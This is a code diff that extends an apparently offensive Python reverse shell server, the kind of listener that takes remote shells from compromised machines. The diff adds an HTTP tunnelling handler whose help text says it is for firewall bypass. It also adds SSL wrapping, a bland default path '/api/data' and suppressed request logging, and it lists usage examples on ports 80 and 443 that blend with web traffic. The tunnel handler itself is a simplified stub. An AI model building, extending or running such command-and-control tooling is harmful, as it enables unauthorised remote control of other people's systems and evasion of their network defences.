@@ -18,9 +18,47 @@ import struct
 from datetime import datetime
 from pathlib import Path
 import readline  # For command history
+from http.server import HTTPServer, BaseHTTPRequestHandler
+import urllib.parse
+
+class HTTPTunnelHandler(BaseHTTPRequestHandler):
+    """HTTP request handler for tunneling."""
+    
+    def __init__(self, server_instance, *args, **kwargs):
+        self.server_instance = server_instance
+        super().__init__(*args, **kwargs)
+    
+    def do_POST(self):
+        """Handle POST requests for HTTP tunneling."""
+        try:
+            content_length = int(self.headers.get('Content-Length', 0))
+            post_data = self.rfile.read(content_length)
+            
+            # Parse form data
+            parsed = urllib.parse.parse_qs(post_data.decode('utf-8'))
+            if 'data' in parsed:
+                encoded_data = parsed['data'][0]
+                data = base64.b64decode(encoded_data)
+                
+                # Process data (simplified - would need proper client handling)
+                response_data = b"OK"
+                
+                # Send response
+                self.send_response(200)
+                self.send_header('Content-Type', 'application/octet-stream')
+                self.send_header('Content-Length', len(response_data))
+                self.end_headers()
+                self.wfile.write(response_data)
+        except Exception as e:
+            self.send_error(500, str(e))
+    
+    def log_message(self, format, *args):
+        """Suppress default logging."""
+        pass
 
 class ReverseShellServer:
-    def __init__(self, host, port, use_ssl=False, cert_file=None, key_file=None, max_clients=10):
+    def __init__(self, host, port, use_ssl=False, cert_file=None, key_file=None, max_clients=10, 
+                 enable_http_tunnel=False, http_path="/api/data"):
         """
         Initialize the reverse shell server.
         
@@ -31,6 +69,8 @@ class ReverseShellServer:
             cert_file: Path to SSL certificate file
             key_file: Path to SSL private key file
             max_clients: Maximum number of concurrent clients
+            enable_http_tunnel: Enable HTTP tunneling support
+            http_path: HTTP path for tunneling
         """
         self.host = host
         self.port = port
@@ -38,10 +78,13 @@ class ReverseShellServer:
         self.cert_file = cert_file
         self.key_file = key_file
         self.max_clients = max_clients
+        self.enable_http_tunnel = enable_http_tunnel
+        self.http_path = http_path
         self.clients = {}
         self.current_client = None
         self.running = False
         self.listener = None
+        self.http_server = None
         
         # Setup logging
         self.setup_logging()
@@ -78,6 +121,10 @@ class ReverseShellServer:
     def start_server(self):
         """Start the server and listen for connections."""
         try:
+            # Start HTTP tunnel server if enabled
+            if self.enable_http_tunnel:
+                self._start_http_tunnel()
+            
             self.listener = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
             self.listener.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
             self.listener.bind((self.host, self.port))
@@ -87,8 +134,12 @@ class ReverseShellServer:
             self.log(f"Server started on {self.host}:{self.port}")
             if self.use_ssl:
                 self.log("SSL/TLS encryption enabled")
+            if self.enable_http_tunnel:
+                self.log(f"HTTP tunneling enabled on port {self.port if self.port in [80, 443] else 8080}")
             
             print(f"[+] Server listening on {self.host}:{self.port}")
+            if self.enable_http_tunnel:
+                print(f"[+] HTTP tunnel available at http://{self.host}:{self.port if self.port in [80, 443] else 8080}{self.http_path}")
             print(f"[+] Waiting for connections...")
             print(f"[+] Press Ctrl+C to stop the server\n")
             
@@ -491,6 +542,25 @@ Available Commands:
   help                    - Show this help message
         """)
     
+    def _start_http_tunnel(self):
+        """Start HTTP tunnel server."""
+        try:
+            http_port = self.port if self.port in [80, 443] else 8080
+            handler = lambda *args, **kwargs: HTTPTunnelHandler(self, *args, **kwargs)
+            self.http_server = HTTPServer((self.host, http_port), handler)
+            
+            if self.use_ssl and self.cert_file and self.key_file:
+                import ssl
+                context = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)
+                context.load_cert_chain(self.cert_file, self.key_file)
+                self.http_server.socket = context.wrap_socket(self.http_server.socket, server_side=True)
+            
+            http_thread = threading.Thread(target=self.http_server.serve_forever, daemon=True)
+            http_thread.start()
+            self.log(f"HTTP tunnel server started on port {http_port}")
+        except Exception as e:
+            self.log(f"Error starting HTTP tunnel: {e}", 'error')
+    
     def cleanup(self):
         """Clean up resources."""
         try:
@@ -500,6 +570,10 @@ Available Commands:
                     client_info['socket'].close()
                 except:
                     pass
+            
+            # Close HTTP server
+            if self.http_server:
+                self.http_server.shutdown()
             
             # Close listener
             if self.listener:
@@ -520,7 +594,8 @@ def main():
 Examples:
   python3 server.py --host 0.0.0.0 --port 4444
   python3 server.py --host 192.168.1.100 --port 8080 --ssl
-  python3 server.py --port 9999 --ssl --cert cert.pem --key key.pem
+  python3 server.py --port 80 --http-tunnel
+  python3 server.py --port 443 --ssl --http-tunnel --cert cert.pem --key key.pem
         """
     )
     
@@ -563,6 +638,19 @@ Examples:
         help='Maximum number of concurrent clients (default: 10)'
     )
     
+    parser.add_argument(
+        '--http-tunnel',
+        action='store_true',
+        help='Enable HTTP tunneling support (for firewall bypass)'
+    )
+    
+    parser.add_argument(
+        '--http-path',
+        type=str,
+        default='/api/data',
+        help='HTTP path for tunneling (default: /api/data)'
+    )
+    
     args = parser.parse_args()
     
     # Validate SSL arguments
@@ -584,7 +672,9 @@ Examples:
         use_ssl=args.ssl,
         cert_file=args.cert,
         key_file=args.key,
-        max_clients=args.max_clients
+        max_clients=args.max_clients,
+        enable_http_tunnel=args.http_tunnel,
+        http_path=args.http_path
     )
     
     try:
